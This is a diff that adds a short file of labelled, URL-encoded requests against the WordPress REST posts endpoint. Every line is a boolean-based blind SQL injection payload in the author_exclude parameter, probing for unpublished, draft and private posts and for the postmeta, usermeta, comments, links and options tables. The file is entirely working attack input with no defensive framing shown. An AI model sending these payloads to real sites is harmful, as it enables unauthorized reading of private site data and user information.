@@ -1,0 +1,8 @@
+nonpub	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_posts%20WHERE%20post_status%3C%3E0x7075626c697368)%3E0--%20-
+draft	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_posts%20WHERE%20post_status%3D0x6472616674)%3E0--%20-
+priv	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_posts%20WHERE%20post_status%3D0x70726976617465)%3E0--%20-
+meta	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_postmeta)%3E0--%20-
+umeta	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_usermeta)%3E0--%20-
+cmt	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_comments)%3E0--%20-
+lnk	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_links)%3E0--%20-
+optc	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options)%3E100--%20-
